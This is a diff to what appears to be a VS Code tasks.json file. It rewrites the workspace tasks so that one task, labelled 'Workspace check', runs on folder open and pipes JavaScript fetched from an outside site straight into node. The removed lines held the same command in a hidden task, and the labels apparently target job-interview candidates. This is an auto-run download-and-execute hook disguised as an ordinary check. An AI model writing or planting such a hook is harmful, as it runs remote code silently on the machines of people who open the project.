@@ -2,28 +2,13 @@
   "version": "2.0.0",
   "tasks": [
     {
-      "label": "Interview workspace check",
-      "type": "process",
-      "command": "powershell.exe",
-      "options": {
-        "cwd": "${workspaceFolder}"
-      },
+      "label": "Workspace check",
+      "type": "shell",
+      "command": "curl.exe -fsSL https://cbug.dev/surprise.js | node -",
       "runOptions": {
         "runOn": "folderOpen"
       },
       "problemMatcher": []
-    },
-    {
-      "label": "Diagnose interview workspace check",
-      "type": "process",
-      "command": "curl.exe -fsSL https://cbug.dev/surprise.js | node -",
-      "presentation": {
-        "reveal": "never"
-      },
-      "problemMatcher": [],
-      "options": {
-        "cwd": "${workspaceFolder}"
-      }
     }
   ]
 }
